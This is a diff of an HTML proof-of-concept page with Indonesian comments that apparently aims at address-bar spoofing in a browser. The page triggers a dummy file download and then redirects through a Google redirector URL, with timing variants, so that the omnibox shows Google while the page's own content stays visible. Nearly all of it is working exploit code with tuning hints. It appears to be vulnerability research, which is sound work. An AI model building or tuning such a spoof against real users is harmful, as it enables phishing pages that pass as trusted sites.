@@ -3,67 +3,48 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC - Download + Redirect Race</title>
+<title>PoC - 1 Download + Redirect</title>
 <script>
 (function () {
-  // URL tujuan redirect (Google redirector lu)
   var TARGET = 'https://www.google.com/goto?url=CAESbwHEIkXXHMMbmMjsiht_J0Qb3S1qRfqU67xLYtsIDATPe5OeHNy5Q0jXITVJ-zkR2FeVBj-P5sv4X6wD3UyuKUKpJbwJ_RwShQvgiPyBvY1dHyoiLmamcSAOV7nPc792atF8QLrGfi0Q8ssGkPXc6g';
 
-  // Jumlah download yang mau dipicu
-  var COUNT = 5;
-  var SIZE = 200 * 1024;
-  var INTERVAL = 60;
-
+  // 1 file download aja
+  var SIZE = 200 * 1024; // 200 KB
   var payload = 'data:application/octet-stream;base64,' + btoa('x'.repeat(SIZE));
 
-  function triggerDownload(i) {
+  function triggerDownload() {
     try {
       var a = document.createElement('a');
       a.href = payload;
-      a.download = 'poc-' + i + '.bin';
+      a.download = 'poc.bin';
       a.style.display = 'none';
       (document.body || document.documentElement).appendChild(a);
       a.click();
       a.remove();
-      console.log('[PoC] download #' + i);
+      console.log('[PoC] download triggered');
     } catch (e) {
-      console.log('[PoC] download error #' + i + ': ' + e.message);
+      console.log('[PoC] download error: ' + e.message);
     }
   }
 
-  function startDownloads() {
-    var i = 0;
-    function next() {
-      if (i >= COUNT) return;
-      i++;
-      triggerDownload(i);
-      setTimeout(next, INTERVAL);
-    }
-    next();
-  }
-
-  // === VARIAN TIMING (pilih salah satu dengan uncomment) ===
-
-  // VARIAN A: download dulu, redirect belakangan
-  startDownloads();
+  // ================= VARIAN 1 =================
+  // Download dulu, redirect belakangan
+  triggerDownload();
   setTimeout(function () {
     console.log('[PoC] redirect ke target');
     location.href = TARGET;
-  }, 200);
+  }, 50); // coba tuning: 0, 50, 100, 200
 
-  // VARIAN B: redirect dulu, download belakangan
-  // location.href = TARGET;
-  // setTimeout(startDownloads, 50);
-
-  // VARIAN C: barengan
-  // startDownloads();
+  // ================= VARIAN 3 =================
+  // Barengan (uncomment kalau mau pakai ini, comment varian 1 dulu)
+  // triggerDownload();
   // location.href = TARGET;
 
 })();
 </script>
 </head>
 <body>
-  <h2>Download + Redirect Race PoC</h2>
-  <p>Kalau redirect ke Google ke-trigger, cek apakah omnibox nyangkut di Google sementara konten ini masih tampil.</p>
+  <h2>1 Download + Redirect Race PoC</h2>
+  <p>Download sekali, lalu redirect ke Google. Cek apakah omnibox nyangkut di Google sementara konten ini masih tampil.</p>
 </body>
 </html>
